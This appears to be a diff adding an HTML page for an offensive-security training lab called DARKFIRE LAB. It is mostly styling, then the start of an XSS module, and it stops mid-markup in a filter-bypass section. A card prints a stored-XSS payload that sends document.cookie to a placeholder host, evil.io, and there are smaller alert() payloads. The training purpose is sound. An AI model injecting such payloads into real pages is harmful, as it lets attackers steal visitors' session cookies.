@@ -1,0 +1,1599 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>DARKFIRE LAB</title>
+<link href="https://fonts.googleapis.com/css2?family=Cabinet+Grotesk:wght@400;500;700;800&family=JetBrains+Mono:wght@300;400;500;700&display=swap" rel="stylesheet">
+<style>
+:root{
+  --bg:#0b0d11;
+  --bg1:#0e1117;
+  --bg2:#12151d;
+  --surface:#161b26;
+  --surface2:#1c2130;
+  --glass:rgba(255,255,255,0.03);
+  --glass2:rgba(255,255,255,0.06);
+  --border:rgba(255,255,255,0.06);
+  --border2:rgba(255,255,255,0.1);
+  --accent:#00e87a;
+  --accent-dim:#00b85f;
+  --accent-glow:rgba(0,232,122,0.12);
+  --accent-glow2:rgba(0,232,122,0.06);
+  --red:#f04060;
+  --red-dim:#c02040;
+  --amber:#f0a020;
+  --blue:#4080f0;
+  --purple:#9060f0;
+  --text:#d4deee;
+  --text2:#7a8aaa;
+  --text3:#3a4560;
+  --sans:'Cabinet Grotesk',sans-serif;
+  --mono:'JetBrains Mono',monospace;
+  --ease:cubic-bezier(.16,1,.3,1);
+}
+*,*::before,*::after{box-sizing:border-box;margin:0;padding:0}
+html{scroll-behavior:smooth}
+body{
+  background:var(--bg);
+  color:var(--text);
+  font-family:var(--sans);
+  font-size:14px;
+  line-height:1.6;
+  min-height:100dvh;
+  overflow-x:hidden;
+}
+
+/* ── NOISE TEXTURE ── */
+body::before{
+  content:'';position:fixed;inset:0;
+  background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='200' height='200'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='0.9' numOctaves='4' stitchTiles='stitch'/%3E%3C/filter%3E%3Crect width='200' height='200' filter='url(%23n)' opacity='0.035'/%3E%3C/svg%3E");
+  pointer-events:none;z-index:9998;opacity:.6;
+}
+
+/* ── AMBIENT ── */
+.ambient{
+  position:fixed;top:-30vh;left:50%;transform:translateX(-50%);
+  width:100vw;height:80vh;
+  background:radial-gradient(ellipse 60% 50% at 50% 0%,rgba(0,232,122,0.07) 0%,transparent 70%);
+  pointer-events:none;z-index:0;
+}
+.ambient-red{
+  position:fixed;bottom:-20vh;right:-10vw;
+  width:50vw;height:60vh;
+  background:radial-gradient(ellipse,rgba(240,64,96,0.05) 0%,transparent 70%);
+  pointer-events:none;z-index:0;
+}
+
+/* ── SCANLINES ── */
+body::after{
+  content:'';position:fixed;inset:0;
+  background:repeating-linear-gradient(0deg,transparent,transparent 3px,rgba(0,0,0,0.06) 3px,rgba(0,0,0,0.06) 4px);
+  pointer-events:none;z-index:9997;
+}
+
+/* ── HEADER ── */
+.header{
+  position:sticky;top:0;z-index:200;
+  height:60px;
+  background:rgba(11,13,17,0.85);
+  backdrop-filter:blur(20px) saturate(150%);
+  border-bottom:1px solid var(--border);
+  display:flex;align-items:center;justify-content:space-between;
+  padding:0 2rem;
+}
+.logo{
+  font-family:var(--sans);font-weight:800;font-size:16px;
+  letter-spacing:-.02em;color:#fff;
+  display:flex;align-items:center;gap:10px;
+}
+.logo-mark{
+  width:28px;height:28px;border-radius:6px;
+  background:var(--accent);
+  display:flex;align-items:center;justify-content:center;
+  flex-shrink:0;
+}
+.logo-mark svg{width:14px;height:14px;fill:#000}
+.logo-sub{color:var(--text2);font-weight:400;font-size:13px;letter-spacing:0}
+.header-chips{display:flex;align-items:center;gap:.75rem}
+.chip{
+  display:flex;align-items:center;gap:6px;
+  padding:5px 12px;border-radius:20px;
+  border:1px solid var(--border2);
+  background:var(--glass);
+  font-family:var(--mono);font-size:10px;font-weight:500;
+  letter-spacing:.06em;text-transform:uppercase;color:var(--text2);
+}
+.chip.live{border-color:rgba(0,232,122,.25);color:var(--accent)}
+.pulse{
+  width:6px;height:6px;border-radius:50%;
+  background:var(--accent);
+  box-shadow:0 0 0 0 rgba(0,232,122,.4);
+  animation:sonar 2s ease infinite;
+}
+@keyframes sonar{
+  0%{box-shadow:0 0 0 0 rgba(0,232,122,.4)}
+  70%{box-shadow:0 0 0 6px rgba(0,232,122,0)}
+  100%{box-shadow:0 0 0 0 rgba(0,232,122,0)}
+}
+
+/* ── MARQUEE ── */
+.marquee-wrap{
+  overflow:hidden;border-bottom:1px solid var(--border);
+  background:var(--bg1);height:32px;display:flex;align-items:center;
+  position:sticky;top:60px;z-index:199;
+}
+.marquee-track{
+  display:flex;gap:0;
+  animation:march 28s linear infinite;
+  white-space:nowrap;will-change:transform;
+}
+.marquee-track:hover{animation-play-state:paused}
+@keyframes march{from{transform:translateX(0)}to{transform:translateX(-50%)}}
+.marquee-item{
+  display:inline-flex;align-items:center;gap:8px;
+  padding:0 1.5rem;font-family:var(--mono);
+  font-size:10px;letter-spacing:.12em;text-transform:uppercase;
+  color:var(--text3);
+}
+.marquee-item .dot{width:4px;height:4px;border-radius:50%;background:var(--text3)}
+.marquee-item.hi{color:var(--accent-dim)}
+.marquee-item.hi .dot{background:var(--accent-dim)}
+
+/* ── NAV ── */
+.nav{
+  background:var(--bg1);
+  border-bottom:1px solid var(--border);
+  padding:0 2rem;
+  display:flex;gap:0;
+  position:sticky;top:92px;z-index:198;
+  overflow-x:auto;
+}
+.nav::-webkit-scrollbar{display:none}
+.nav-tab{
+  padding:0 1.5rem;height:46px;
+  font-family:var(--sans);font-size:13px;font-weight:500;
+  letter-spacing:-.01em;
+  color:var(--text2);
+  border:none;background:none;cursor:pointer;
+  border-bottom:2px solid transparent;
+  transition:color .18s,border-color .18s;
+  white-space:nowrap;
+  display:flex;align-items:center;gap:8px;
+  position:relative;
+}
+.nav-tab:hover{color:var(--text)}
+.nav-tab.active{color:#fff;border-bottom-color:var(--accent)}
+.nav-tab .tnum{
+  font-family:var(--mono);font-size:10px;
+  color:var(--text3);transition:color .18s;
+}
+.nav-tab.active .tnum{color:var(--accent-dim)}
+
+/* ── PAGE SYSTEM ── */
+.page{display:none;animation:fadein .3s var(--ease)}
+.page.active{display:block}
+@keyframes fadein{from{opacity:0;transform:translateY(6px)}to{opacity:1;transform:none}}
+
+/* ── CONTAINER ── */
+.container{max-width:1340px;margin:0 auto;padding:3rem 2rem}
+@media(max-width:768px){.container{padding:2rem 1rem}}
+
+/* ── SECTION HEADER — asymmetric left-rail style ── */
+.sh{
+  display:grid;
+  grid-template-columns:3px 1fr;
+  gap:0 1.5rem;
+  margin-bottom:3rem;
+  align-items:start;
+}
+.sh-rail{
+  width:3px;height:100%;min-height:60px;
+  background:linear-gradient(180deg,var(--accent) 0%,transparent 100%);
+  border-radius:2px;
+}
+.sh-tag{
+  font-family:var(--mono);font-size:10px;font-weight:500;
+  letter-spacing:.15em;text-transform:uppercase;
+  color:var(--accent-dim);margin-bottom:.4rem;
+}
+.sh-title{
+  font-family:var(--sans);font-weight:800;font-size:28px;
+  letter-spacing:-.04em;color:#fff;line-height:1.1;
+  margin-bottom:.5rem;
+}
+.sh-desc{font-size:14px;color:var(--text2);max-width:520px;line-height:1.65}
+
+/* ── GRID SYSTEM ── */
+.g2{display:grid;grid-template-columns:1fr 1fr;gap:1.25rem}
+.g3{display:grid;grid-template-columns:1fr 1fr 1fr;gap:1.25rem}
+.g-asym{display:grid;grid-template-columns:3fr 2fr;gap:1.25rem}
+.g-asym-r{display:grid;grid-template-columns:2fr 3fr;gap:1.25rem}
+@media(max-width:900px){.g2,.g3,.g-asym,.g-asym-r{grid-template-columns:1fr}}
+.mb-sm{margin-bottom:.75rem}
+.mb{margin-bottom:1.25rem}
+.mb-lg{margin-bottom:2rem}
+.mb-xl{margin-bottom:3rem}
+
+/* ── SPOTLIGHT CARD ── */
+.card{
+  background:var(--surface);
+  border:1px solid var(--border);
+  border-radius:12px;overflow:hidden;
+  position:relative;transition:border-color .25s;
+}
+.card::before{
+  content:'';position:absolute;inset:0;border-radius:12px;
+  background:radial-gradient(600px circle at var(--mx,50%) var(--my,50%),rgba(0,232,122,0.06),transparent 40%);
+  opacity:0;transition:opacity .4s;pointer-events:none;z-index:1;
+}
+.card:hover::before{opacity:1}
+.card:hover{border-color:rgba(0,232,122,.2)}
+.card-head{
+  padding:.875rem 1.25rem;
+  background:var(--surface2);
+  border-bottom:1px solid var(--border);
+  display:flex;align-items:center;justify-content:space-between;
+  position:relative;z-index:2;
+}
+.card-title{
+  font-family:var(--sans);font-size:13px;font-weight:600;
+  letter-spacing:-.01em;color:var(--text);
+  display:flex;align-items:center;gap:.5rem;
+}
+.card-body{padding:1.25rem;position:relative;z-index:2}
+
+/* ── GLASS CARD variant ── */
+.glass-card{
+  background:var(--glass);
+  border:1px solid var(--border);
+  border-radius:12px;
+  box-shadow:inset 0 1px 0 rgba(255,255,255,0.06);
+  position:relative;overflow:hidden;
+  transition:border-color .25s,background .25s;
+}
+.glass-card:hover{
+  border-color:rgba(0,232,122,.25);
+  background:var(--glass2);
+}
+.glass-card .accent-rail{
+  position:absolute;top:0;left:0;
+  width:3px;height:100%;
+  background:var(--accent);
+  opacity:.8;
+}
+.glass-card.danger .accent-rail{background:var(--red)}
+.glass-card.warning .accent-rail{background:var(--amber)}
+.glass-card.info .accent-rail{background:var(--blue)}
+.glass-card.purple .accent-rail{background:var(--purple)}
+.glass-card-body{padding:1.25rem 1.25rem 1.25rem 1.5rem}
+.gc-tag{
+  font-family:var(--mono);font-size:9px;font-weight:600;
+  letter-spacing:.15em;text-transform:uppercase;
+  margin-bottom:.5rem;
+}
+.gc-tag.green{color:var(--accent-dim)}
+.gc-tag.red{color:var(--red)}
+.gc-tag.amber{color:var(--amber)}
+.gc-tag.blue{color:var(--blue)}
+.gc-tag.purple{color:var(--purple)}
+.gc-title{
+  font-family:var(--sans);font-size:15px;font-weight:700;
+  color:#fff;letter-spacing:-.02em;margin-bottom:.5rem;
+}
+.gc-body{font-size:13px;color:var(--text2);line-height:1.7}
+.gc-code{
+  background:rgba(0,0,0,.4);
+  border:1px solid rgba(255,255,255,.06);
+  border-radius:6px;
+  padding:.6rem .875rem;
+  margin-top:.75rem;
+  font-family:var(--mono);font-size:11px;color:var(--accent);
+  overflow-x:auto;line-height:1.6;
+}
+
+/* ── TERMINAL ── */
+.term{
+  background:#06080c;
+  border:1px solid var(--border);
+  border-radius:8px;overflow:hidden;
+}
+.term-bar{
+  background:var(--surface2);
+  padding:.5rem .875rem;
+  display:flex;align-items:center;gap:.5rem;
+  border-bottom:1px solid var(--border);
+}
+.tdot{width:9px;height:9px;border-radius:50%}
+.tdot.r{background:#ff5f57}.tdot.y{background:#febc2e}.tdot.g{background:#28c840}
+.tlab{
+  margin-left:.5rem;
+  font-family:var(--mono);font-size:10px;
+  color:var(--text3);letter-spacing:.05em;
+}
+.term-body{
+  padding:1rem 1.25rem;
+  font-family:var(--mono);font-size:12px;line-height:1.9;
+  color:#7a96c0;
+}
+.tg{color:var(--accent)}.tr{color:var(--red)}.ta{color:var(--amber)}.tb{color:var(--blue)}.td{color:var(--text3)}.tw{color:#fff}
+
+/* ── INPUTS ── */
+.field-label{
+  font-family:var(--mono);font-size:10px;font-weight:600;
+  letter-spacing:.1em;text-transform:uppercase;
+  color:var(--text3);margin-bottom:.4rem;display:block;
+}
+.sandbox-input{
+  width:100%;
+  background:#06080c;
+  border:1px solid var(--border2);
+  border-radius:8px;
+  padding:.75rem 1rem;
+  font-family:var(--mono);font-size:12px;
+  color:var(--accent);outline:none;
+  transition:border-color .2s,box-shadow .2s;
+  resize:vertical;min-height:80px;
+  line-height:1.6;
+}
+.sandbox-input:focus{
+  border-color:var(--accent-dim);
+  box-shadow:0 0 0 3px var(--accent-glow2);
+}
+.sandbox-input::placeholder{color:var(--text3)}
+.sinput{min-height:unset;height:42px;resize:none}
+
+/* ── BUTTONS ── */
+.btn{
+  display:inline-flex;align-items:center;gap:.4rem;
+  padding:.55rem 1.1rem;
+  font-family:var(--sans);font-size:12px;font-weight:600;
+  letter-spacing:-.01em;
+  border:none;border-radius:7px;
+  cursor:pointer;transition:all .15s var(--ease);
+  position:relative;overflow:hidden;
+}
+.btn:active{transform:scale(.97) translateY(1px)}
+.btn-primary{
+  background:var(--accent);color:#000;
+  box-shadow:0 0 0 1px rgba(0,232,122,.2) inset;
+}
+.btn-primary:hover{
+  background:#00ff88;
+  box-shadow:0 0 20px rgba(0,232,122,.25),0 0 0 1px rgba(0,232,122,.4) inset;
+}
+.btn-ghost{
+  background:transparent;color:var(--text2);
+  border:1px solid var(--border2);
+}
+.btn-ghost:hover{border-color:rgba(255,255,255,.2);color:var(--text);background:var(--glass2)}
+.btn-danger{background:var(--red);color:#fff}
+.btn-danger:hover{background:#ff5070;box-shadow:0 0 16px rgba(240,64,96,.3)}
+.btn-row{display:flex;gap:.625rem;margin-top:.875rem;flex-wrap:wrap}
+
+/* ── OUTPUT BOX ── */
+.output{
+  background:#06080c;
+  border:1px solid var(--border);
+  border-radius:8px;padding:1rem 1.125rem;
+  font-family:var(--mono);font-size:12px;
+  min-height:64px;margin-top:.875rem;
+  color:var(--text);word-break:break-all;
+  transition:border-color .3s;line-height:1.7;
+}
+.output.ok{border-color:rgba(0,232,122,.3)}
+.output.bad{border-color:rgba(240,64,96,.3)}
+.output.info{border-color:rgba(64,128,240,.3)}
+
+/* ── BADGES ── */
+.badge{
+  display:inline-flex;align-items:center;
+  padding:.18rem .6rem;border-radius:4px;
+  font-family:var(--mono);font-size:9px;font-weight:600;
+  letter-spacing:.1em;text-transform:uppercase;
+}
+.bg{background:rgba(0,232,122,.1);color:var(--accent);border:1px solid rgba(0,232,122,.2)}
+.br{background:rgba(240,64,96,.1);color:var(--red);border:1px solid rgba(240,64,96,.2)}
+.ba{background:rgba(240,160,32,.1);color:var(--amber);border:1px solid rgba(240,160,32,.2)}
+.bb{background:rgba(64,128,240,.1);color:var(--blue);border:1px solid rgba(64,128,240,.2)}
+.bp{background:rgba(144,96,240,.1);color:var(--purple);border:1px solid rgba(144,96,240,.2)}
+
+/* ── EXPANDABLE SCENARIOS ── */
+.xrow{
+  border:1px solid var(--border);
+  border-radius:8px;
+  overflow:hidden;margin-bottom:.6rem;
+  background:var(--glass);
+  transition:border-color .2s;
+}
+.xrow:hover{border-color:var(--border2)}
+.xrow.open{border-color:rgba(0,232,122,.2)}
+.xrow-head{
+  padding:.75rem 1rem;
+  display:flex;align-items:center;justify-content:space-between;
+  cursor:pointer;
+  font-family:var(--sans);font-size:13px;font-weight:500;color:var(--text);
+  gap:.75rem;
+}
+.xrow-head:hover{color:#fff}
+.xrow-body{
+  display:none;
+  padding:0 1rem 1rem;
+  border-top:1px solid var(--border);
+}
+.xrow.open .xrow-body{display:block}
+.xrow.open .xarrow{transform:rotate(180deg)}
+.xarrow{transition:transform .2s;color:var(--text3);font-size:12px}
+
+/* ── CHECKLIST ── */
+.ck{list-style:none;display:flex;flex-direction:column}
+.ck li{
+  display:flex;align-items:flex-start;gap:.75rem;
+  font-size:13px;color:var(--text2);
+  padding:.5rem 0;
+  border-bottom:1px solid var(--border);
+}
+.ck li:last-child{border-bottom:none}
+.ci{flex-shrink:0;margin-top:2px;font-size:12px}
+
+/* ── PHISHING INDICATORS ── */
+.phi{
+  display:flex;align-items:flex-start;gap:.625rem;
+  padding:.5rem .875rem;border-radius:6px;
+  margin-bottom:.4rem;font-size:12px;line-height:1.5;
+  font-family:var(--sans);
+}
+.phi.red{background:rgba(240,64,96,.07);border:1px solid rgba(240,64,96,.15);color:#ff8090}
+.phi.green{background:rgba(0,232,122,.06);border:1px solid rgba(0,232,122,.15);color:var(--accent-dim)}
+.phi.amber{background:rgba(240,160,32,.07);border:1px solid rgba(240,160,32,.15);color:var(--amber)}
+.phi-icon{flex-shrink:0;font-size:13px;margin-top:0}
+
+/* ── TIP / WARNING ── */
+.tip{
+  background:rgba(0,232,122,.06);
+  border:1px solid rgba(0,232,122,.18);
+  border-radius:6px;padding:.625rem .875rem;
+  font-size:12px;color:var(--accent-dim);
+  margin-top:.75rem;line-height:1.6;
+  display:block;
+}
+.tip b{color:var(--accent);font-weight:700}
+.note{
+  background:rgba(240,160,32,.06);
+  border:1px solid rgba(240,160,32,.18);
+  border-radius:6px;padding:.625rem .875rem;
+  font-size:12px;color:var(--amber);
+  margin-top:.75rem;line-height:1.6;
+}
+.note b{font-weight:700}
+
+/* ── DATA TABLE ── */
+.dt{width:100%;border-collapse:collapse;font-size:12px}
+.dt th{
+  text-align:left;padding:.5rem .875rem;
+  font-family:var(--mono);font-size:9px;letter-spacing:.12em;text-transform:uppercase;
+  color:var(--text3);border-bottom:1px solid var(--border);font-weight:500;
+}
+.dt td{
+  padding:.5rem .875rem;border-bottom:1px solid var(--border);
+  color:var(--text2);vertical-align:middle;
+}
+.dt tr:hover td{background:rgba(255,255,255,.02)}
+.dt tr.hl td{background:rgba(240,64,96,.05);color:var(--text)}
+.dt tr:last-child td{border-bottom:none}
+
+/* ── MOCK BROWSER ── */
+.browser{
+  background:#0a0d14;
+  border:1px solid var(--border);
+  border-radius:10px;overflow:hidden;
+}
+.browser-bar{
+  background:var(--surface2);
+  padding:.55rem .875rem;
+  display:flex;align-items:center;gap:.625rem;
+  border-bottom:1px solid var(--border);
+}
+.b-dots{display:flex;gap:5px}
+.b-dot{width:9px;height:9px;border-radius:50%}
+.url-bar{
+  flex:1;background:rgba(0,0,0,.3);
+  border:1px solid var(--border);
+  border-radius:4px;padding:.28rem .7rem;
+  font-family:var(--mono);font-size:11px;color:var(--text2);
+  display:flex;align-items:center;gap:.35rem;
+  white-space:nowrap;overflow:hidden;text-overflow:ellipsis;
+}
+.b-content{padding:1.25rem}
+
+/* ── IDOR DEMO ── */
+.idor-req{
+  background:#06080c;
+  border:1px solid var(--border);
+  border-radius:8px;padding:.875rem 1rem;
+  font-family:var(--mono);font-size:12px;line-height:1.9;color:#7a96c0;
+}
+.idor-id{
+  background:rgba(240,64,96,.15);
+  border:1px solid rgba(240,64,96,.3);
+  border-radius:3px;padding:0 5px;
+  color:var(--red);cursor:pointer;
+  transition:background .15s;
+}
+.idor-id:hover{background:rgba(240,64,96,.25)}
+
+/* ── CAMPAIGN PHASES ── */
+.cphase{
+  border:1px solid var(--border);
+  border-radius:8px;overflow:hidden;
+  margin-bottom:.6rem;
+  background:var(--glass);
+  transition:border-color .2s;
+}
+.cphase:hover{border-color:var(--border2)}
+.cphase.open{border-color:rgba(0,232,122,.2)}
+.cph-head{
+  padding:.75rem 1rem;
+  display:flex;align-items:center;justify-content:space-between;
+  cursor:pointer;gap:.75rem;
+}
+.cph-title{font-size:13px;font-weight:600;color:var(--text);display:flex;align-items:center;gap:.75rem}
+.cph-body{
+  display:none;padding:0 1rem 1rem;
+  border-top:1px solid var(--border);
+  font-size:13px;color:var(--text2);line-height:1.7;
+  padding-top:.875rem;
+}
+.cphase.open .cph-body{display:block}
+.cphase.open .xarrow{transform:rotate(180deg)}
+
+/* ── PROGRESS ── */
+.prog-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:1rem;margin-bottom:2.5rem}
+@media(max-width:700px){.prog-grid{grid-template-columns:1fr}}
+.prog-card{
+  background:var(--surface);border:1px solid var(--border);
+  border-radius:10px;padding:1rem 1.125rem;
+}
+.prog-label{font-family:var(--mono);font-size:9px;letter-spacing:.12em;text-transform:uppercase;color:var(--text3);margin-bottom:.25rem}
+.prog-name{font-family:var(--sans);font-size:14px;font-weight:600;color:var(--text);margin-bottom:.6rem;letter-spacing:-.01em}
+.prog-track{height:3px;background:rgba(255,255,255,.06);border-radius:2px;overflow:hidden}
+.prog-fill{height:100%;border-radius:2px;transition:width 1.2s var(--ease)}
+.prog-hint{font-family:var(--mono);font-size:10px;color:var(--text3);margin-top:.35rem}
+
+/* ── CSP TABLE ── */
+.csp-row{
+  display:grid;grid-template-columns:220px 1fr 90px;
+  gap:.75rem;padding:.55rem .5rem;
+  font-size:12px;align-items:center;
+  border-bottom:1px solid var(--border);
+  border-radius:4px;
+}
+.csp-row:last-child{border-bottom:none}
+.csp-row:hover{background:rgba(255,255,255,.02)}
+.csp-dir{color:var(--blue);font-family:var(--mono);font-size:11px}
+.csp-desc{color:var(--text2)}
+@media(max-width:700px){.csp-row{grid-template-columns:1fr}}
+
+/* ── QUIZ ── */
+.qopt{
+  display:block;
+  background:var(--glass);
+  border:1px solid var(--border);
+  border-radius:7px;
+  padding:.7rem 1rem;margin-bottom:.4rem;
+  cursor:pointer;font-size:13px;
+  color:var(--text);transition:all .15s;
+  text-align:left;width:100%;
+  font-family:var(--sans);font-weight:400;
+  line-height:1.5;
+}
+.qopt:hover{border-color:var(--border2);background:var(--glass2)}
+.qopt.correct{border-color:var(--accent);background:rgba(0,232,122,.08);color:var(--accent)}
+.qopt.wrong{border-color:var(--red);background:rgba(240,64,96,.08);color:var(--red)}
+.qopt:disabled{cursor:not-allowed}
+.qfb{
+  display:none;margin-top:.875rem;
+  padding:.875rem 1rem;border-radius:7px;
+  font-size:13px;line-height:1.7;
+}
+.qfb.show{display:block}
+.qfb.correct{background:rgba(0,232,122,.06);border:1px solid rgba(0,232,122,.2);color:#80e0b0}
+.qfb.wrong{background:rgba(240,64,96,.06);border:1px solid rgba(240,64,96,.2);color:#f08090}
+
+/* ── SCORE BAR ── */
+.sbar-wrap{background:rgba(255,255,255,.05);border-radius:3px;height:5px;overflow:hidden;margin-top:.4rem}
+.sbar{height:100%;background:linear-gradient(90deg,var(--accent-dim),var(--accent));border-radius:3px;transition:width .8s var(--ease);box-shadow:0 0 8px rgba(0,232,122,.3)}
+
+/* ── DIVIDER ── */
+.divider{border:none;border-top:1px solid var(--border);margin:1.5rem 0}
+
+/* ── STAGGER LOAD ── */
+@keyframes rise{from{opacity:0;transform:translateY(12px)}to{opacity:1;transform:none}}
+.stagger>*{
+  animation:rise .5s var(--ease) both;
+}
+.stagger>*:nth-child(1){animation-delay:.05s}
+.stagger>*:nth-child(2){animation-delay:.1s}
+.stagger>*:nth-child(3){animation-delay:.15s}
+.stagger>*:nth-child(4){animation-delay:.2s}
+.stagger>*:nth-child(5){animation-delay:.25s}
+.stagger>*:nth-child(6){animation-delay:.3s}
+
+/* ── FLASH ── */
+@keyframes flash{0%{border-color:var(--accent);box-shadow:0 0 16px rgba(0,232,122,.3)}100%{border-color:var(--border);box-shadow:none}}
+.flashed{animation:flash 1.4s var(--ease)}
+
+/* ── SCROLLBAR ── */
+::-webkit-scrollbar{width:5px;height:5px}
+::-webkit-scrollbar-track{background:var(--bg)}
+::-webkit-scrollbar-thumb{background:var(--border2);border-radius:3px}
+::-webkit-scrollbar-thumb:hover{background:rgba(255,255,255,.15)}
+
+/* ── GLOW TEXT ── */
+.glow{text-shadow:0 0 20px rgba(0,232,122,.5)}
+
+code{
+  font-family:var(--mono);font-size:11px;
+  background:rgba(0,232,122,.08);
+  border:1px solid rgba(0,232,122,.15);
+  border-radius:3px;padding:0 4px;
+  color:var(--accent-dim);
+}
+</style>
+</head>
+<body>
+
+<div class="ambient"></div>
+<div class="ambient-red"></div>
+
+<!-- ── HEADER ── -->
+<header class="header">
+  <div class="logo">
+    <div class="logo-mark">
+      <svg viewBox="0 0 14 14"><path d="M2 2h4v4H2zm6 0h4v4H8zM2 8h4v4H2zm6 2l2-2 2 2-2 2z"/></svg>
+    </div>
+    DARKFIRE LAB
+    <span class="logo-sub">/ Offensive Security Training</span>
+  </div>
+  <div class="header-chips">
+    <div class="chip live"><span class="pulse"></span>Training Active</div>
+    <div class="chip" id="scoreChip">Score: <span id="totalScore">0</span>&nbsp;/ 10</div>
+  </div>
+</header>
+
+<!-- ── MARQUEE ── -->
+<div class="marquee-wrap" aria-hidden="true">
+  <div class="marquee-track">
+    <span class="marquee-item hi"><span class="dot"></span>XSS</span>
+    <span class="marquee-item"><span class="dot"></span>Stored Payload</span>
+    <span class="marquee-item"><span class="dot"></span>Cookie Hijack</span>
+    <span class="marquee-item hi"><span class="dot"></span>Phishing</span>
+    <span class="marquee-item"><span class="dot"></span>Domain Spoof</span>
+    <span class="marquee-item"><span class="dot"></span>DKIM Fail</span>
+    <span class="marquee-item hi"><span class="dot"></span>IDOR</span>
+    <span class="marquee-item"><span class="dot"></span>Sequential IDs</span>
+    <span class="marquee-item"><span class="dot"></span>Auth Bypass</span>
+    <span class="marquee-item"><span class="dot"></span>Evilginx2</span>
+    <span class="marquee-item"><span class="dot"></span>Event Handler</span>
+    <span class="marquee-item"><span class="dot"></span>CSP Bypass</span>
+    <span class="marquee-item hi"><span class="dot"></span>XSS</span>
+    <span class="marquee-item"><span class="dot"></span>Stored Payload</span>
+    <span class="marquee-item"><span class="dot"></span>Cookie Hijack</span>
+    <span class="marquee-item hi"><span class="dot"></span>Phishing</span>
+    <span class="marquee-item"><span class="dot"></span>Domain Spoof</span>
+    <span class="marquee-item"><span class="dot"></span>DKIM Fail</span>
+    <span class="marquee-item hi"><span class="dot"></span>IDOR</span>
+    <span class="marquee-item"><span class="dot"></span>Sequential IDs</span>
+    <span class="marquee-item"><span class="dot"></span>Auth Bypass</span>
+    <span class="marquee-item"><span class="dot"></span>Evilginx2</span>
+    <span class="marquee-item"><span class="dot"></span>Event Handler</span>
+    <span class="marquee-item"><span class="dot"></span>CSP Bypass</span>
+  </div>
+</div>
+
+<!-- ── NAV ── -->
+<nav class="nav">
+  <button class="nav-tab active" onclick="switchTab('xss',this)"><span class="tnum">01</span>XSS</button>
+  <button class="nav-tab" onclick="switchTab('phishing',this)"><span class="tnum">02</span>Phishing</button>
+  <button class="nav-tab" onclick="switchTab('idor',this)"><span class="tnum">03</span>IDOR</button>
+  <button class="nav-tab" onclick="switchTab('quiz',this)"><span class="tnum">04</span>Challenge</button>
+</nav>
+
+<!-- ═══════════════════ PAGE 1 — XSS ═══════════════════ -->
+<div class="page active" id="page-xss">
+<div class="container">
+
+  <div class="sh">
+    <div class="sh-rail"></div>
+    <div>
+      <div class="sh-tag">Module 01</div>
+      <div class="sh-title">Cross-Site Scripting</div>
+      <div class="sh-desc">How injected JavaScript executes in a victim's browser context — and what defenses actually stop it.</div>
+    </div>
+  </div>
+
+  <div class="prog-grid">
+    <div class="prog-card">
+      <div class="prog-label">Module 01</div>
+      <div class="prog-name">XSS</div>
+      <div class="prog-track"><div class="prog-fill" id="prog-xss" style="width:0%;background:var(--accent)"></div></div>
+      <div class="prog-hint" id="prog-xss-label">0 payloads analyzed</div>
+    </div>
+    <div class="prog-card">
+      <div class="prog-label">Module 02</div>
+      <div class="prog-name">Phishing</div>
+      <div class="prog-track"><div class="prog-fill" id="prog-phish" style="width:0%;background:var(--amber)"></div></div>
+      <div class="prog-hint" id="prog-phish-label">0 analyzed</div>
+    </div>
+    <div class="prog-card">
+      <div class="prog-label">Challenge</div>
+      <div class="prog-name">Quiz Score</div>
+      <div class="prog-track"><div class="prog-fill" id="prog-quiz" style="width:0%;background:var(--blue)"></div></div>
+      <div class="prog-hint" id="prog-quiz-label">0 / 10</div>
+    </div>
+  </div>
+
+  <!-- XSS Types — asymmetric bento -->
+  <div class="g-asym mb-lg stagger">
+    <div class="glass-card danger">
+      <div class="accent-rail"></div>
+      <div class="glass-card-body">
+        <div class="gc-tag red">Most Dangerous — Type 02</div>
+        <div class="gc-title">Stored XSS</div>
+        <div class="gc-body">Payload saved to the database. Executes in every visitor's browser — automatically, without any crafted link. The legitimate page itself becomes the trap.</div>
+        <div class="gc-code">&lt;img src=x onerror=fetch('//evil.io?c='+document.cookie)&gt;</div>
+      </div>
+    </div>
+    <div style="display:flex;flex-direction:column;gap:1.25rem">
+      <div class="glass-card">
+        <div class="accent-rail"></div>
+        <div class="glass-card-body">
+          <div class="gc-tag green">Type 01</div>
+          <div class="gc-title">Reflected XSS</div>
+          <div class="gc-body">Payload in URL, echoed in response. Fires once per click. Victim must click a crafted link.</div>
+          <div class="gc-code">GET /search?q=&lt;script&gt;alert(1)&lt;/script&gt;</div>
+        </div>
+      </div>
+      <div class="glass-card info">
+        <div class="accent-rail"></div>
+        <div class="glass-card-body">
+          <div class="gc-tag blue">Type 03</div>
+          <div class="gc-title">DOM-Based XSS</div>
+          <div class="gc-body">Payload never touches the server. Page JS reads attacker-controlled input and writes it unsafely into the DOM.</div>
+          <div class="gc-code">el.innerHTML = location.hash.slice(1)</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- Sandbox + Bypasses -->
+  <div class="g2 mb-lg">
+    <div class="card">
+      <div class="card-head">
+        <div class="card-title">Injection Sandbox</div>
+        <span class="badge ba">Simulated</span>
+      </div>
+      <div class="card-body">
+        <label class="field-label">Paste or type a payload:</label>
+        <textarea class="sandbox-input" id="xssInput" placeholder="&lt;script&gt;alert(1)&lt;/script&gt;&#10;&lt;img src=x onerror=alert(document.cookie)&gt;&#10;&quot; onmouseover=&quot;alert(1)"></textarea>
+        <div class="btn-row">
+          <button class="btn btn-primary" onclick="analyzeXSS()">Analyze</button>
+          <button class="btn btn-ghost" onclick="loadXSSExample()">Next Example</button>
+          <button class="btn btn-ghost" onclick="clearXSS()">Clear</button>
+        </div>
+        <div class="output" id="xssOutput"><span style="color:var(--text3)">Analysis result appears here</span></div>
+      </div>
+    </div>
+
+    <div class="card">
+      <div class="card-head">
+        <div class="card-title">Filter Bypass Techniques</div>
+        <span class="badge br">Offensive</span>
+      </div>
+      <div class="card-body">
+        <div class="xrow" onclick="toggleScenario(this)">
+          <div class="xrow-head">
+            <div style="display:flex;align-items:center;gap:.625rem"><span class="badge ba">Bypass</span> When &lt;script&gt; is blocked</div>
+            <span class="xarrow">▾</span>
+          </div>
+          <div class="xrow-body">
+            <div class="term" style="margin-top:.75rem">
